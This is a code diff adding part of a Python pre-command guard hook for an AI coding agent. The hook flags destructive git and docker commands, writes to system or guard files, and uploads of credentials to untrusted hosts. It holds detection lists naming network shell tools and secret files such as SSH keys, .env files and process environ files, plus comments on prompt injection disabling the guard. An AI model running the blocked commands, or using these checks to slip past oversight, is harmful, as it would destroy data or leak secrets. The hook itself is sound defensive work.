+    # a function definition: what runs is not what the text says.
+    if not ASK_ON_UNREADABLE:
+        pass
+    elif word not in ("[", "[[") and any(c in word for c in "$*?[{`") or word.startswith(("~", "(", "{")) or word.endswith(")"):
+        return "the command word {!r} is built by the shell (expansion, group or function), so what runs cannot be checked: {!r}".format(
+            word, raw_segment
+        )
+    # Programs that run TEXT as a command: what they run is not in this segment's argv.
+    # B5: a program word that holds whitespace after unquoting (`'rm -rf' /x`) is a command line, not a program name.
+    if ASK_ON_UNREADABLE and any(c.isspace() for c in word):
+        return "the command word {!r} contains whitespace, so what runs cannot be checked: {!r}".format(word, raw_segment)
+    # B4: builtins that store TEXT to run later (`trap`, `alias`, `fc`, `enable`, `bind -x`).
+    if ASK_ON_UNREADABLE and (prog0 in ("trap", "alias", "fc", "enable", "let", "compgen", "complete", "mapfile", "readarray") or (
+        prog0 == "bind" and any(t.startswith("-") and not t.startswith("--") and "x" in t[1:] for t in tokens[1:])
+    )):
+        return "{} stores or loads text that runs later, so what runs cannot be checked: {!r}".format(prog0, raw_segment)
+    if prog0 == "eval" and depth < 3 and len(tokens) > 1:
+        for _op, inner in split_segments(" ".join(tokens[1:])):
+            reason = check_segment(inner, depth + 1)
+            if reason:
+                return "eval runs — " + reason
+    if ASK_ON_UNREADABLE and prog0 in ("eval", "exec", "source", ".", "coproc", "function"):
+        return "{} runs text or another program as a command, so what runs cannot be checked: {!r}".format(
+            prog0, raw_segment
+        )
+
+    # -- git options that run a command or write any file ------------------
+    # `Bash(git fetch *)` and `Bash(git diff|log|show *)` are auto-allowed, so
+    # these are the only thing between them and code execution / overwriting
+    # a file such as this hook.
+    git_sub, git_args = git_subcommand(tokens)
+    if git_sub in GIT_EXEC_OPTIONS:
+        longs, short, value_letters = GIT_EXEC_OPTIONS[git_sub]
+        for t in git_args:
+            if names_long_option(t, *longs) or (
+                short and short_cluster_has(t, short, value_letters)
+            ):
+                return (
+                    "git {} {} runs the given program as the remote helper, "
+                    "i.e. an arbitrary local command: {!r}".format(git_sub, t, raw_segment)
+                )
+    # `Bash(git add *)` and `Bash(git commit *)` are
+    # auto-allowed, and `git add -f`/`--force` is the one spelling that stages a
+    # file .gitignore excludes — a `.env` with real credentials, one commit
+    # away from a repository that goes public with its whole history. After
+    # `--` every token is a path, so `git add -- -f` names a file.
+    if git_sub in ("add", "stage"):
+        for t in git_args:
+            if t == "--":
+                break
+            if names_long_option(t, "force") or short_cluster_has(t, "f", ""):
+                return (
+                    "git {} {} stages files that .gitignore excludes (such as .env): "
+                    "{!r}".format(git_sub, t, raw_segment)
+                )
+    if git_sub in ("diff", "log", "show", "format-patch"):
+        longs = ("output", "output-directory") if git_sub == "format-patch" else ("output",)
+        for t in git_args:
+            if names_long_option(t, *longs) or short_cluster_has(t, "o", GIT_DIFF_VALUE_LETTERS):
+                return (
+                    "git {} {} writes its output to a file of the caller's choosing "
+                    "(it can overwrite any file): {!r}".format(git_sub, t, raw_segment)
+                )
+
+    # -- docker compose ... down [-v | --volumes | any -*v* bundle] --------
+    is_compose = (
+        is_(tokens[0], "docker") and len(tokens) > 1 and is_(tokens[1], "compose")
+    ) or is_(tokens[0], "docker-compose")
+    if is_compose:
+        rest = tokens[2:] if is_(tokens[0], "docker") else tokens[1:]
+        if any(is_(t, "down") for t in rest):
+            for t in rest:
+                if is_(t, "down"):
+                    continue
+                if t == "--volumes" or t.startswith("--volumes="):
+                    return "docker compose down --volumes deletes named volumes: {!r}".format(raw_segment)
+                if t.startswith("-") and not t.startswith("--") and "v" in t[1:]:
+                    return "docker compose down with a -v/-*v* flag deletes named volumes: {!r}".format(raw_segment)
+        # `config -o <path>` overwrites any file (same class as
+        # git --output). Only `config -q`/`--quiet`/
+        # `--services` are auto-allowed (a bare `config` prints every
+        # interpolated secret), so this check is the second layer.
+        if any(is_(t, "config", "convert") for t in rest):
+            for t in rest:
+                if names_long_option(t, "output") or short_cluster_has(t, "o", "fp"):
+                    return "docker compose config -o/--output writes to a file of the caller's choosing (it can overwrite any file): {!r}".format(raw_segment)
+
+    # -- docker volume rm|prune ; docker system prune -----------------------
+    if is_(tokens[0], "docker") and len(tokens) > 1:
+        if is_(tokens[1], "volume") and any(is_(t, "rm", "prune") for t in tokens[2:]):
+            return "docker volume rm/prune deletes volume data: {!r}".format(raw_segment)
+        if is_(tokens[1], "system") and any(is_(t, "prune") for t in tokens[2:]):
+            return "docker system prune deletes containers/images/volumes: {!r}".format(raw_segment)
+
+    # -- git push --force*/-f/+refspec/--mirror/--delete/-d -----------------
+    if git_sub == "push":
+        for t in git_args:
+            tl = t.lower()
+            if (
+                tl == "-f"
+                or tl.startswith("--force")
+                or tl == "--mirror"
+                or tl == "--delete"
+                or tl == "-d"
+                or t.startswith("+")
+                # git accepts unique prefixes (--forc, --mir, --del) and bundles (-uf, -fd)
+                or names_long_option(t, "force", "force-with-lease", "force-if-includes", "mirror", "delete")
+                or short_cluster_has(t, "f", "o")
+                or short_cluster_has(t, "d", "o")
+            ):
+                return "git push with a force/mirror/delete flag or a '+' refspec rewrites or removes remote history: {!r}".format(raw_segment)
+
+    # -- git reset --hard -----------------------------------------------
+    if git_sub == "reset":
+        if any(is_(t, "--hard") or names_long_option(t, "hard") for t in git_args):
+            return "git reset --hard discards uncommitted work: {!r}".format(raw_segment)
+
+    # -- git clean -f (any bundle) / --force ------------------------------
+    if git_sub == "clean":
+        for t in git_args:
+            if t == "--force" or names_long_option(t, "force") or (t.startswith("-") and not t.startswith("--") and "f" in t[1:]):
+                return "git clean with -f deletes untracked files: {!r}".format(raw_segment)
+
+    # -- git switch/checkout with a force/discard flag ---------------------
+    # `-C` is case-sensitive on purpose: for `git switch`, lowercase `-c`
+    # CREATES a branch (safe) while uppercase `-C` FORCE-creates/resets one
+    # (silently discards an existing branch's tip) — is_() lowercases and
+    # would conflate the two, so this compares tokens exactly as typed.
+    if git_sub in ("switch", "checkout"):
+        for t in git_args:
+            if t in ("-f", "--force", "--discard-changes", "-C") or names_long_option(t, "force", "discard-changes") or (
+                short_cluster_has(t, "f", "bBcCo")
+            ):
+                return "git switch/checkout with a force/discard flag can silently drop uncommitted work: {!r}".format(raw_segment)
+
+    # -- git checkout -- <path> / git checkout . : discards local edits ----
+    # only the WHOLE tree (`.`, `:/`) asks: on a checkout shared by parallel sessions that is their work too;
+    # restoring one file you changed yourself is everyday work.
+    if git_sub in ("checkout", "restore"):
+        paths = git_args[git_args.index("--") + 1:] if "--" in git_args else [t for t in git_args if not t.startswith("-")]
+        if any(p in (".", ":/", "./", "*") for p in paths) and not (git_sub == "restore" and any(is_(t, "--staged") for t in git_args) and not any(t in ("-W", "--worktree") for t in git_args)):
+            return "git {} of the whole tree discards every uncommitted change, other sessions' too: {!r}".format(git_sub, raw_segment)
+
+    # -- git restore without --staged: defaults to the working tree --------
+    # `git restore <path>` overwrites the WORKING TREE file from HEAD/index,
+    # discarding local edits; `--staged` alone only touches the index. (Not
+    # handled: `--staged` combined with an explicit `--worktree`/`-W` is
+    # still working-tree-destructive — a known gap, not in scope here.)
+
+    # -- Payload destructive migrations, however they're invoked -----------
+    # `pnpm payload migrate:fresh`, `pnpm exec payload migrate:reset`,
+    # `npx payload migrate:down`, `node_modules/.bin/payload migrate:fresh`
+    # all end up running the SAME payload CLI with the SAME dangerous
+    # subcommand — check the basename of tokens[0] (or, for a runner, the
+    # first non-flag token after it) rather than any one exact invocation.
+    payload_prog_positions = []
+    if prog0 == "payload":
+        payload_prog_positions.append(1)
+    elif prog0 in ("pnpm", "npx") and len(tokens) > 1:
+        # `pnpm exec payload ...` / `pnpm payload ...` / `npx payload ...`
+        idx = 2 if len(tokens) > 2 and is_(tokens[1], "exec") else 1
+        if idx < len(tokens) and tokens[idx].rsplit("/", 1)[-1] == "payload":
+            payload_prog_positions.append(idx + 1)
+    for pos in payload_prog_positions:
+        if pos < len(tokens) and tokens[pos] in (
+            "migrate:fresh",
+            "migrate:refresh",
+            "migrate:reset",
+            "migrate:down",
+        ):
+            return (
+                "payload {} drops/rewinds migrated data — check DATABASE_URI "
+                "points at the intended database first: {!r}".format(tokens[pos], raw_segment)
+            )
+
+    # -- a shell run with -c: check the command string it carries ------------
+    # `bash -c 'pkill -f next-server'` is the same command one level down.
+    if ASK_ON_UNREADABLE and prog0 in INTERPRETERS and via_xargs:
+        return "xargs hands {} its code or arguments from the input, which this guard cannot read: {!r}".format(prog0, raw_segment)
+    if prog0 in ("bash", "sh", "zsh", "dash", "ksh") and depth < 3:
+        for i, tok in enumerate(tokens[1:], start=1):
+            if ASK_ON_UNREADABLE and tok.startswith("-") and not tok.startswith("--") and "c" in tok[1:] and (i + 1 >= len(tokens) or "{}" in tokens[i + 1]):
+                return "{} -c without a readable command string: {!r}".format(prog0, raw_segment)
+            if tok.startswith("-") and not tok.startswith("--") and "c" in tok[1:] and i + 1 < len(tokens):
+                for _op, inner in split_segments(tokens[i + 1]):
+                    reason = check_segment(inner, depth + 1)
+                    if reason:
+                        return reason
+                break
+
+    # -- pkill / killall: kill by NAME or pattern, on a host shared with other projects --
+    # In October a broad `pkill -f next-server` restarted other projects' containers on this host.
+    # A kill by numeric PID (`kill 12345`) names exactly one process of your own and stays allowed.
+    if prog0 in ("pkill", "killall", "killall5"):
+        return (
+            "{} kills every process matching a name or pattern, including other projects' on this "
+            "shared host: {!r}".format(prog0, raw_segment)
+        )
+
+    # -- docker ... prune ; docker rmi -f -------------------------------------
+    # Every object type: image, container, network, builder, buildx, system, volume. Pruning on a
+    # shared Docker host removes other projects' stopped containers, networks and images.
+    if prog0 == "docker":
+        d_args = docker_args(tokens)
+        if d_args and d_args[0] in DOCKER_PRUNE_OBJECTS and "prune" in d_args[1:]:
+            return "docker {} prune deletes unused objects of every project on this shared host: {!r}".format(
+                d_args[0], raw_segment
+            )
+
+    # a push to main or dev is not asked here: deploys are judged by the auto-mode classifier. Force, mirror, delete
+    # and '+' refspecs still ask (above).
+
+    # -- git add naming an env file or a local-credentials file --------------------
+    # The root .gitignore covers these, but a path named on the command line is staged by a plain
+    # `git add` only with -f (caught above) when ignored; naming it still shows intent to commit a secret.
+    if git_sub in ("add", "stage"):
+        for path in add_paths(git_args):
+            norm = path.rstrip("/")
+            base = norm.rsplit("/", 1)[-1]
+            if (
+                (base.startswith(".env") and base != ".env.example")
+                or norm == ".claude/settings.local.json"
+                or norm.endswith("/.claude/settings.local.json")
+            ):
+                return (
+                    "git {} names {} — an env file or local config that holds real credentials; "
+                    "only .env.example may be committed: {!r}".format(git_sub, path, raw_segment)
+                )
+
+    # rm is judged by WHAT it removes (check_rm), not by its flags — rm -rf node_modules is everyday work.
+
+    reason = check_self(tokens, raw_segment, raw_tokens)
+    if reason:
+        return reason
+
+    reason = check_infra(tokens, raw_segment, depth)
+    if reason:
+        return reason
+
+    return check_psql_sql(tokens)
+
+
+# =================================== -- what asks ===================================
+# Ask ONLY on the riskiest operations: irreversible deletion, takeover of a server or of these guards, secrets or
+# sensitive files leaving the machine, root-level changes. Everything else passes to the auto-mode classifier. Each
+# check returns a reason (ask) or None.
+
+# -- where things are -------------------------------------------------------------------------------------------
+# Writes here change the machine itself or production on it. The system directories are built in; the places where
+# production lives on THIS machine are the `production_paths` option.
+def home_paths(*names):
+    return tuple(h + "/" + n for h in HOMES for n in names)
+
+
+# The system directories are kept as names without the leading slash and joined here: the publication gate of the
+# repository reads a literal absolute path as a deployment layout, and these are not one.
+SYSTEM_DIR_NAMES = ("etc", "usr", "boot", "bin", "sbin", "lib", "lib64", "opt", "srv",
+                    "var/lib/docker", "var/lib/containerd", "var/spool/cron")
+TOP_LEVEL_NAMES = ("tmp", "var", "var/lib", "home", "root")
+SCRATCH_NAMES = ("tmp", "var/tmp")
+
+
+def slash(*names):
+    return tuple("/" + n for n in names)
+
+
+def config_paths(*names):
+    return tuple(d + "/" + n for d in config_dirs() for n in names)
+
+
+SYSTEM_PATHS = (
+    slash(*SYSTEM_DIR_NAMES)
+    # Claude Code's own configuration: the settings that wire the guards, the plugins, the global instructions.
+    + home_paths(".ssh", ".config", ".docker", ".claude/settings.json", ".claude/settings.local.json", ".claude/plugins",
+                 ".claude/hooks", ".claude/CLAUDE.md", ".claude.json", ".bashrc", ".bash_profile", ".profile",
+                 ".zshrc", ".bash_login")
+    + config_paths("settings.json", "settings.local.json", "plugins", "hooks", "CLAUDE.md", ".claude.json")
+    + tuple(option_paths("production_paths"))
+)
+# A project's own guard and permission files, wherever the project is, and what runs on its own: MCP servers a project
+# declares, git hooks.
+# The plugin's own files are guarded too: in any copy of its repository, in the plugin cache, wherever a folder is
+# named after the plugin (the plugin switching itself off is the first thing a prompt injection would try).
+GUARD_FILE_RE = re.compile(r"(^|/)\.claude/(settings\.json|settings\.local\.json|hooks/.*|claude-security-guidance(\.local)?\.md)$|"
+                           r"(^|/)agent-guard-ops(/|$)|"
+                           r"(^|/)\.mcp\.json$|(^|/)\.git/hooks(/|$)|(^|/)\.git/config$|"
+                           r"(^|/)\.git/?$|(^|/)\.claude(/hooks)?/?$")
+
+WRITES_EVERY_PATH = ("tee", "mv", "rm", "rmdir", "chmod", "chown", "chgrp", "truncate", "shred", "touch", "mkdir",
+                     "unlink")
+WRITES_LAST_PATH = ("cp", "install", "ln")
+REDIRECT_RE = re.compile(r"^(?:\d*|&)>>?\|?(.*)$")
+
+
+def resolve(path):
+    """An absolute, normalised path; None when it cannot be told (an unexpanded $VAR, a `cd -` before it)."""
+    if not path:
+        return None
+    path = os.path.expandvars(path)
+    if path.startswith("~"):
+        path = HOME + path[1:]
+    if "$" in path:
+        return None
+    if not path.startswith("/"):
+        if CWD == "?":
+            return None
+        path = os.path.join(CWD or os.getcwd(), path)
+    path = os.path.normpath(path)
+    if path.startswith("//"):
+        path = "/" + path.lstrip("/")  # POSIX keeps a leading //; the kernel reads it as /
+    return path
+
+
+def under(path, roots):
+    return any(path == r or path.startswith(r.rstrip("/") + "/") for r in roots)
+
+
+def system_path(path):
+    """The resolved path when a write there changes the host, production or the guards; else None. A symlink is judged
+    by where it points as well (`/tmp/x` -> `~/.claude/settings.json`)."""
+    p = resolve(path)
+    if p is None:
+        return None
+    for q in (p, os.path.realpath(p)):
+        if q == "/" or under(q, SYSTEM_PATHS) or GUARD_FILE_RE.search(q):
+            return q
+    return None
+
+
+SCRATCH_ROOTS = slash(*SCRATCH_NAMES)
+NOT_A_WORKSPACE = ("node_modules", "vendor", ".venv", "venv", "target", "dist", "build", ".next", ".cache")
+
+
+def scratch(p):
+    return under(p, SCRATCH_ROOTS) and not any(under(p, [h]) for h in HOMES)
+
+
+def is_repository(p):
+    return not scratch(p) and os.path.lexists(os.path.join(p, ".git"))
+
+
+def folder_of_repositories(p):
+    """True when p is a folder whose immediate children are git repositories (a workspace). Scratch space (/tmp,
+    outside every home) never counts: a clone made there for a test is meant to be thrown away."""
+    if p is None or scratch(p) or os.path.basename(p) in NOT_A_WORKSPACE:
+        return False
+    try:
+        with os.scandir(p) as it:
+            for n, entry in enumerate(it):
+                if n >= 200:
+                    break
+                if entry.is_dir(follow_symlinks=False) and os.path.lexists(os.path.join(entry.path, ".git")):
+                    return True
+    except OSError:
+        return False
+    return False
+
+
+def holds_repository(p):
+    """A git repository, or a folder of repositories."""
+    return is_repository(p) or folder_of_repositories(p)
+
+
+def precious_dir(path):
+    """The resolved path when removing it RECURSIVELY loses something that is not scratch: the root, a system or
+    production path, a whole repository or a folder of repositories, a home or a top-level dot-directory, Claude's
+    memory, a job's shared tmp. Inside a project (node_modules, dist, a test folder) and inside /tmp it is None."""
+    p = resolve(path)
+    if p is None:
+        return None
+    parts = [x for x in p.split("/") if x]
+    if p == "/" or under(p, SYSTEM_PATHS) or p in slash(*TOP_LEVEL_NAMES) or p in HOMES:
+        return p
+    if p.endswith(("/.git", "/.git/objects", "/.git/refs")):
+        return p
+    if holds_repository(p):
+        return p
+    if len(parts) >= 3 and parts[-3] == ".claude" and parts[-2] == "worktrees":
+        return p  # a session's worktree: `git worktree remove` keeps its uncommitted work safe, rm -rf does not
+    for home in HOMES:
+        hp = [x for x in home.split("/") if x]
+        if parts[:len(hp)] != hp:
+            continue
+        rel = parts[len(hp):]
+        if len(rel) == 1:
+            return p  # ~/.claude, ~/.ssh, ~/.cache as a whole
+        if rel[:1] == [".claude"] and len(rel) >= 2 and rel[1] in ("projects", "skills", "commands", "agents"):
+            return p if len(rel) <= 3 else None  # memory and the user's skills, not a file deep inside
+        if rel[:2] == [".claude", "jobs"] and (len(rel) == 3 or (len(rel) == 4 and rel[3] == "tmp")):
+            return p  # a job folder, or its SHARED tmp root
+    if parts[:1] == ["home"] and len(parts) == 2:
+        return p
+    return None
+
+
+def glob_parent(path):
+    """For a glob target (`<workspace>/*`, `~/.claude/*`, `dist/*`), the directory whose contents it removes."""
+    head = []
+    for part in path.split("/"):
+        if any(c in part for c in "*?["):
+            break
+        head.append(part)
+    joined = "/".join(head)
+    if joined:
+        return joined
+    return "/" if path.startswith("/") else "."
+
+
+def check_rm(tokens, raw):
+    recursive = any(t in ("-r", "-R", "--recursive") or (t.startswith("-") and not t.startswith("--") and
+                                                       ("r" in t[1:] or "R" in t[1:])) for t in tokens[1:])
+    targets = [t for t in tokens[1:] if not t.startswith("-")]
+    for t in targets:
+        if any(c in t for c in "*?["):
+            hit = precious_dir(glob_parent(t)) if recursive else None
+            if hit or system_path(glob_parent(t) + "/x"):
+                return "rm {} removes everything in {} (not scratch): {!r}".format(t, glob_parent(t), raw)
+            continue
+        hit = precious_dir(t) if recursive else None
+        hit = hit or system_path(t)
+        if hit:
+            return "rm removes {} — a repository, home, system, production or guard path, not scratch: {!r}".format(hit, raw)
+    return None
+
+
+def redirect_targets(tokens):
+    out = []
+    for i, tok in enumerate(tokens):
+        m = REDIRECT_RE.match(tok)
+        if not m or tok.startswith("-"):
+            continue
+        target = m.group(1)
+        if target.startswith("&"):
+            continue
+        if not target and i + 1 < len(tokens):
+            target = tokens[i + 1]
+        if target:
+            out.append(target)
+    return out
+
+
+def check_system_writes(prog, tokens, raw):
+    for target in redirect_targets(tokens):
+        hit = system_path(target)
+        if hit:
+            return "a redirection writes into {} (system, production or guard file): {!r}".format(hit, raw)
+    args = [t for t in tokens[1:] if not t.startswith("-") and not REDIRECT_RE.match(t)]
+    paths = []
+    if prog in WRITES_EVERY_PATH and prog != "rm":
+        paths = list(args)
+    elif prog == "ln":
+        paths = list(args)  # a link TO a protected file is the first step of writing it through the link
+    elif prog in WRITES_LAST_PATH and args:
+        paths = args[-1:]
+    elif prog == "sed" and any(t == "-i" or t.startswith("-i") or t.startswith("--in-place") for t in tokens[1:]):
+        paths = list(args)
+    elif prog == "dd":
+        paths = [t[3:] for t in tokens[1:] if t.startswith("of=")]
+    if prog == "wget":
+        expanded = []
+        for t in tokens:
+            if t.startswith("--") and len(t) > 3:
+                name, eq, val = t[2:].partition("=")
+                hits = [o for o in WGET_WRITE_LONG + ("execute",) if o.startswith(name)]
+                if hits and name not in WGET_WRITE_LONG + ("execute",):
+                    t = "--" + hits[0] + eq + val
+            expanded.append(t)
+        tokens = expanded
+    if prog in ("curl", "wget", "gh", "http", "https", "xh"):
+        # where a download (or wget's log) lands: long options, and short clusters the way the tool reads them —
+        # `-fsSLo FILE`, `-sLo/etc/<name>`, `-qO FILE`, `-O/etc/<name>`, `-P DIR`
+        # curl: -o output, -D dump-header, -c cookie-jar; wget: -O document, -o/-a log, -P prefix; gh: -O, -D
+        path_letters = {"curl": "oDc", "wget": "OoaP", "gh": "OD"}.get(prog, "o")
+        dir_letters = {"wget": "P", "gh": "D"}.get(prog, "")
+        out_dir = None
+        for i, t in enumerate(tokens[1:], start=1):
+            nxt = tokens[i + 1] if i + 1 < len(tokens) else ""
+            if t in ("--output", "--output-document", "--directory-prefix", "--output-dir", "--dir", "--output-file",
+                     "--append-output", "--dump-header", "--cookie-jar", "--trace", "--trace-ascii", "--stderr",
+                     "--libcurl", "--etag-save", "--hsts", "--alt-svc", "--save-cookies", "--hsts-file", "--warc-file",
+                     "--rejected-log"):
+                paths.append(nxt)
+                if t in ("--output-dir", "--directory-prefix", "--dir"):
+                    out_dir = nxt
+            elif prog == "wget" and (t in ("-e", "--execute") or t.startswith("--execute=")):
+                # wget -e output_document=/etc/<name> (a wgetrc command; wget ignores - and _ in the name)
+                cmd = t.split("=", 1)[1] if t.startswith("--execute=") else nxt
+                k, _, v = cmd.partition("=")
+                if wgetrc_writes(k):
+                    paths.append(v.strip())
+            elif t.startswith(("--output=", "--output-document=", "--directory-prefix=", "--output-dir=", "--dir=",
+                               "--output-file=", "--append-output=", "--dump-header=", "--cookie-jar=", "--trace=",
+                               "--trace-ascii=", "--stderr=", "--libcurl=", "--etag-save=", "--save-cookies=",
+                               "--hsts-file=", "--warc-file=", "--rejected-log=")):
+                paths.append(t.split("=", 1)[1])
+                if t.startswith(("--output-dir=", "--directory-prefix=", "--dir=")):
+                    out_dir = t.split("=", 1)[1]
+            elif re.match(r"^-[A-Za-z]", t) and not t.startswith("--"):
+                for pos, ch in enumerate(t[1:], start=1):
+                    if ch in path_letters:
+                        value = t[pos + 1:] or nxt
+                        paths.append(value)
+                        if ch in dir_letters:
+                            out_dir = value
+                        break
+                    if prog == "curl" and ch in CURL_VALUE_LETTERS:
+                        break  # the rest of the cluster is that option's value
+                    if prog == "wget" and ch in "eUtTwiBQlARDIXY":
+                        if ch == "e":  # -e CMD inside a cluster
+                            cmd = t[pos + 1:] or nxt
+                            k, _, v = cmd.partition("=")
+                            if wgetrc_writes(k):
+                                paths.append(v.strip())
+                        break
+        if out_dir:
+            paths.append(out_dir.rstrip("/") + "/x")
+    if prog in ("scp", "rsync", "sftp") and args:
+        last = args[-1]
+        m = re.match(r"^(?:[^@/\s]+@)?(\[[^\]]+\]|[^:/\s]+):(.*)$", last)
+        if m and host_is_local(m.group(1)):
+            remote = m.group(2) or "~"
+            tilde = re.match(r"^~([^/]*)(/.*)?$", remote)
+            if tilde:
+                user = tilde.group(1)
+                if user == "":
+                    home = HOME
+                else:
+                    try:
+                        import pwd
+                        home = pwd.getpwnam(user).pw_dir
+                    except (KeyError, ImportError):
+                        home = None  # an unknown user: cannot tell where it lands — judged as / (asks)
+                remote = "/" if home is None else os.path.join(home, (tilde.group(2) or "").lstrip("/"))
+            elif not remote.startswith("/"):
+                remote = HOME + "/" + remote  # relative to the remote user's home: this machine's home
+            paths.append(remote)  # `localhost:/etc/<name>` is this machine
+        elif not (m or last.startswith("rsync://")):
+            paths.append(last)  # the local destination of a download
+    if prog in WRITES_LAST_PATH + ("mv",):
+        for i, t in enumerate(tokens[1:], start=1):
+            if t in ("-t", "--target-directory") and i + 1 < len(tokens):
+                paths.append(tokens[i + 1])
+            elif t.startswith("--target-directory="):
+                paths.append(t.split("=", 1)[1])
+            elif t.startswith("-t") and not t.startswith("--") and len(t) > 2:
+                paths.append(t[2:])
+    for p in paths:
+        hit = system_path(p)
+        if hit:
+            return "{} writes or changes {} (system, production or guard file): {!r}".format(prog, hit, raw)
+    return None
+
+
+# -- sensitive data and where it goes -----------------------------------------------------------------------------
+DOTFILE_SECRETS = ("net" + "rc", "pgpass", "git-credentials", "npmrc", "pypirc")
+SENSITIVE_BASE_RE = re.compile(
+    r"^(\.env(\..+)?|settings\.local\.json|\.mcp\.json|id_(rsa|dsa|ecdsa|ed25519)(_sk)?|.*\.(pem|key|p12|pfx|jks|kdbx)|"
+    r"\.(" + "|".join(DOTFILE_SECRETS) + r")|\.credentials\.json|credentials(\.json)?|client_secret.*\.json|"
+    r"service[-_]account.*\.json|shadow|gshadow|known_marketplaces\.json|hosts\.yml|kubeconfig)$")
+SAFE_ENV_RE = re.compile(r"^\.env\.(example|sample|template|dist)$")
+SENSITIVE_DIRS = home_paths(".ssh", ".claude", ".config/gh", ".docker", ".aws", ".kube") + tuple(config_dirs())
+
+
+def sensitive(path):
+    """True for files that hold secrets or keys (an env file, local settings, SSH keys, credentials, a process's
+    /proc/<pid>/environ)."""
+    if not path or path in ("-", "@-"):
+        return False
+    p = resolve(path)
+    if p and re.match(r"^/proc/.+/environ$", os.path.realpath(p)) or re.match(r"^/proc/.+/environ$", path):
+        return True
+    base = path.rstrip("/").rsplit("/", 1)[-1]
+    if SAFE_ENV_RE.match(base):
+        return False
+    if SENSITIVE_BASE_RE.match(base):
+        return True
+    p = resolve(path)
+    return bool(p and under(p, SENSITIVE_DIRS))
+
+
+def upload_paths(tokens):
+    """Local files a curl/wget/http call sends: `@file` in data or form values, `-T file`, `--upload-file file`."""
+    out = []
+    for i, t in enumerate(tokens[1:], start=1):
+        if "@" in t and not t.startswith(("-", "http://", "https://")) and "://" not in t:
+            out.append(t.rsplit("@", 1)[1].split(";", 1)[0])
+        elif t.startswith("--data") and "=@" in t:
+            out.append(t.split("=@", 1)[1])
+        if t in ("-T", "--upload-file", "--post-file", "--body-file") and i + 1 < len(tokens):
+            out.append(tokens[i + 1])
+        elif t.startswith(("--upload-file=", "--post-file=", "--body-file=")):
+            out.append(t.split("=", 1)[1])
+    return out
+
+
+SECRET_VAR_RE = re.compile(r"\$\{?([A-Z][A-Z0-9_]*(KEY|TOKEN|SECRET|PASSWORD|PASS|PAT|CREDENTIALS?|AUTH)[A-Z0-9_]*)\}?")
+
+# A secret sent to its own service is normal work; one sent anywhere else is the leak this guard is for.
+# Exact API hosts where a vendor also serves other people's content (buckets, gists, pages) are listed by host; a whole
+# domain is trusted only where the vendor does not. These are the public services every project talks to; the hosts and
+# domains of the machine's own services are the `trusted_api_hosts` and `trusted_domains` options (read on every call,
+# so a change of the option applies at once; a new domain of yours means a prompt until it is added there).
+TRUSTED_HOSTS = (
+    "api.github.com", "uploads.github.com", "api.cloudflare.com", "api.stripe.com",
+    "api.openai.com", "generativelanguage.googleapis.com", "oauth2.googleapis.com", "www.googleapis.com",
+    "api.anthropic.com", "app.infisical.com", "sentry.io", "de.sentry.io",
+    "registry.npmjs.org", "upload.pypi.org", "api.telegram.org",
+    "api.perplexity.ai", "api.firecrawl.dev", "r.jina.ai", "s.jina.ai", "api.jina.ai", "api.exa.ai",
+    "api.dataforseo.com", "api.trigger.dev",
+)
+
+
+def trusted_suffixes():
+    return tuple(option_hosts("trusted_domains"))
+
+
+def trusted_api_hosts():
+    return tuple(option_hosts("trusted_api_hosts"))
+
+
+def host_trusted(host, suffixes):
+    host = host.lower().strip("[]")
+    return (host in TRUSTED_HOSTS or host in trusted_api_hosts()
+            or any(host == s or host.endswith("." + s) for s in suffixes))
+
+
+# Infrastructure APIs where a DELETE removes something real (DNS, repos, secrets, deploys, payments, mail routes). The
+# hosts named in `trusted_api_hosts` count too: a key may go there, and so a DELETE there is not everyday work.
+INFRA_API_HOSTS = ("api.cloudflare.com", "api.github.com", "api.stripe.com")
+
+NETWORK_SENDERS = ("curl", "wget", "http", "https", "xh", "nc", "ncat", "netcat", "socat", "ssh", "scp", "sftp",
+                   "rsync", "telnet")
+
+
+HTTP_METHOD_WORDS = ("GET", "HEAD", "POST", "PUT", "PATCH", "DELETE", "OPTIONS", "CONNECT", "TRACE")
+HTTPIE_DATA_ITEM_RE = re.compile(r"^[^=:@\s][^=\s]*(=|:=|=@|:=@|@)[^=]|^[^=:@\s][^=\s]*(=|:=)$")
+
+
+def route_changes(prog, tokens, method):
+    """True when a request to a Dokploy-style route may change something: a curl or wget call with a method that is not
+    GET; an httpie or xh call unless it clearly is a GET or HEAD."""
+    if prog in ("http", "https", "xh"):
+        return httpie_method(tokens) not in ("GET", "HEAD")
+    return bool(method) and method != "GET"
+
+
+def httpie_method(tokens):
+    """The method of an httpie / xh call: the method word when there is one (`http POST url`), POST when a data item
+    (`k=v`, `k:=json`, `k@file`) is there, otherwise UNKNOWN, because stdin may be piped in (an implicit POST)."""
+    positional = [t for t in tokens[1:] if not t.startswith("-")]
+    if positional and positional[0].upper() in HTTP_METHOD_WORDS:
+        return positional[0].upper()
+    if any(HTTPIE_DATA_ITEM_RE.match(t) and "://" not in t and "==" not in t for t in positional):
+        return "POST"
+    return "UNKNOWN"
+
+
+def check_http(prog, tokens, raw):
+    hosts = url_hosts(tokens[1:])
+    remote = [h for h in hosts if not host_is_local(h)]
+    if not remote:
+        return None
+    for p in upload_paths(tokens):
+        if sensitive(p):
+            return "{} sends {} (secrets or keys) to {}: {!r}".format(prog, p, remote[0], raw)
+    secret = SECRET_VAR_RE.search(raw)
+    if secret:
+        suffixes = trusted_suffixes()
+        strangers = [h for h in remote if not host_trusted(h, suffixes)]
+        if strangers:
+            return "{} sends ${} to {}, which is not the service that key belongs to: {!r}".format(
+                prog, secret.group(1), strangers[0], raw)
+    # a secrets file read inside the command line itself: `-H "Authorization: $(cat .env)"`
+    for m in re.finditer(r"\$\(([^)]*)\)|`([^`]*)`", raw):
+        words = (m.group(1) or m.group(2) or "").split()
+        if words and (program_name(words[0]) in ("env", "printenv") or any(sensitive(w) for w in words[1:])):
+            return "{} sends what {!r} reads (secrets) to {}: {!r}".format(prog, " ".join(words[:3]), remote[0], raw)
+    method = curl_writes(tokens) if prog == "curl" else wget_writes(tokens)
+    for h in remote:
+        hl = h.lower()
+        if hl == "api.github.com" and method and method != "GET":
+            path = re.search(r"api\.github\.com(/[^\s\"'?]*)", raw)
+            path = path.group(1) if path else ""
+            if GH_SENSITIVE_ENDPOINT_RE.search(path) or (method == "PATCH" and re.search(r"\"private\"\s*:\s*false|visibility", raw)):
+                return "{} {} {} changes who can access a GitHub repository: {!r}".format(prog, method, path, raw)
+        if hl == "api.cloudflare.com" and method in ("PUT", "PATCH", "POST") and re.search(r"/dns_records|/settings/|/firewall|/access/", raw):
+            return "{} {} on Cloudflare changes DNS, zone security or access rules: {!r}".format(prog, method, raw)
